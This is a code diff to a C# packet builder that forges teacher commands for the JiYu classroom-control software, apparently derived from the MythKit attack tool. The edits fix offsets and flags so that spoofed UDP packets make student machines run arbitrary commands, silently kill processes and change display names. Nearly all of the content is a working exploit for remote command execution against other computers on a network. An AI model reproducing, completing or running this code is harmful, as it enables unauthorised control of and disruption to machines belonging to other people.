@@ -41,7 +41,7 @@ public static class JiYuPacket
 
     private static void WriteU32(byte[] buf, int off, uint v) => BitConverter.GetBytes(v).CopyTo(buf, off);
 
-    /// <summary>DMOC 通用头：magic+版本+bodyLen+GUID16。bodyLen 为 DMOC 全长（小端）。</summary>
+    /// <summary>DMOC 通用头：magic+版本+bodyLen+GUID16。bodyLen 是头之后正文区的声明长度（小端）；线上总长为 28+bodyLen。</summary>
     private static byte[] DmocHead(uint bodyLen, byte[] guid)
     {
         var b = new byte[12 + 16];
@@ -77,7 +77,8 @@ public static class JiYuPacket
         const int bodyLen = 0x22A;
         byte[] guid = Guid16();
         byte[] head = DmocHead(bodyLen, guid);
-        var body = new byte[bodyLen - 28];
+        // MythKit 抓包模板：声明 0x22A（正文 554B）之后还有 28B DMOC 头，线上总长 582B。
+        var body = new byte[bodyLen];
 
         WriteU32(body, 0, TeacherSrcPort);            // @28 超时/源端口 0x4E20
         IpBytes(teacherIp).CopyTo(body, 4);           // @32 教师IP
@@ -94,15 +95,18 @@ public static class JiYuPacket
         return Concat(head, body);
     }
 
-    // ---- ② 远程运行命令（DMOC，906 字节含 IP 头，payload 878=0x36E）----
-    // MythKit CommandAttack.xaml.cs:52-112；发往学生机 UDP 4705。
-    // @0x40 命令路径 UTF-16 pad 572；参数 pad 892；@892 窗口模式（0 正常/1 最小化/2 最大化）。
+    // ---- ② 远程运行命令（DMOC，906 字节 = 28B 头 + 878B 声明正文）----
+    // 对照 MythKit CommandAttack.xaml.cs ConstructPacket 的实际写入位置：
+    // 绝对 @60 起是命令字段（补零到 @572），@572 起是参数字段（补零到 @892），@892/@896 各一个 DWORD。
+    // NoTopDomain 的真实抓包模板默认 @892=1、@896=1；实测 0/0 会被 StudentMain 静默忽略，1/1 才执行。
+    // 注意不是“路径 pad572 + 参数 pad232”：参考实现按线上绝对偏移补到 572/892/906。
     public static byte[] BuildRemoteRun(string teacherIp, string command, string arguments = "", uint showMode = 0)
     {
         const int bodyLen = 0x36E;
         byte[] guid = Guid16();
         byte[] head = DmocHead(bodyLen, guid);
-        var body = new byte[bodyLen - 28];
+        // 声明 0x36E 是正文长度，线上须带 28B DMOC 头，共 906B。
+        var body = new byte[bodyLen];
 
         WriteU32(body, 0, TeacherSrcPort);
         IpBytes(teacherIp).CopyTo(body, 4);
@@ -112,9 +116,10 @@ public static class JiYuPacket
         WriteU32(body, 20, 0);
         WriteU32(body, 24, 0x0F);       // cmdId 远程运行
         WriteU32(body, 28, 1);          // fallback
-        Utf16Pad(command, 572).CopyTo(body, 32);       // @60 (0x3C) 命令路径 UTF-16 pad 572
-        Utf16Pad(arguments, 232).CopyTo(body, 604);    // @632 参数 pad 232
-        WriteU32(body, 836, showMode);                 // @864 窗口模式（0 正常/1 最小化/2 最大化）
+        Utf16Pad(command, 512).CopyTo(body, 32);       // 绝对 @60..571：命令路径 UTF-16LE（最多 512B）
+        Utf16Pad(arguments, 320).CopyTo(body, 544);    // 绝对 @572..891：参数 UTF-16LE（最多 320B）
+        WriteU32(body, 864, showMode == 0 ? 1u : showMode); // 绝对 @892：真实模板默认 1（0 视作默认）
+        WriteU32(body, 868, 1u);                            // 绝对 @896：真实模板固定 1
         return Concat(head, body);
     }
 
@@ -125,7 +130,8 @@ public static class JiYuPacket
         const int bodyLen = 0x39E;
         byte[] guid = Guid16();
         byte[] head = DmocHead(bodyLen, guid);
-        var body = new byte[bodyLen - 28];
+        // 声明 0x39E 是正文长度，线上须带 28B DMOC 头，共 954B。
+        var body = new byte[bodyLen];
 
         WriteU32(body, 0, TeacherSrcPort);
         IpBytes(teacherIp).CopyTo(body, 4);
@@ -532,7 +538,7 @@ public static class JiYuPacket
         const int bodyLen = 0x36E;
         byte[] guid = Guid16();
         byte[] head = DmocHead(bodyLen, guid);
-        var body = new byte[bodyLen - 28];
+        var body = new byte[bodyLen];
 
         WriteU32(body, 0, TeacherSrcPort);
         IpBytes(teacherIp).CopyTo(body, 4);
@@ -542,7 +548,7 @@ public static class JiYuPacket
         WriteU32(body, 20, 0);
         WriteU32(body, 24, 0x12 | 0x10000000);       // cmdId 终止远程进程 | 强制无提示
         WriteU32(body, 28, 1);                       // fallback（对 0x12 语义待确认，沿用 1）
-        Utf16Pad(procName, 572).CopyTo(body, 32);    // @60 (0x3C) 进程名 UTF-16 pad 572
+        Utf16Pad(procName, 512).CopyTo(body, 32);    // 绝对 @60 起：与参考命令行布局一致的 512B 文本区
         return Concat(head, body);
     }
 
@@ -553,7 +559,7 @@ public static class JiYuPacket
         const int bodyLen = 0x36E;
         byte[] guid = Guid16();
         byte[] head = DmocHead(bodyLen, guid);
-        var body = new byte[bodyLen - 28];
+        var body = new byte[bodyLen];
 
         WriteU32(body, 0, TeacherSrcPort);
         IpBytes(teacherIp).CopyTo(body, 4);
@@ -563,7 +569,7 @@ public static class JiYuPacket
         WriteU32(body, 20, 0);
         WriteU32(body, 24, 0x05);                    // cmdId 改显示名
         WriteU32(body, 28, 1);                       // fallback
-        Utf16Pad(newName, 572).CopyTo(body, 32);     // @60 (0x3C) 新名称 UTF-16 pad 572
+        Utf16Pad(newName, 512).CopyTo(body, 32);     // 绝对 @60 起：与参考命令行布局一致的 512B 文本区
         return Concat(head, body);
     }
 
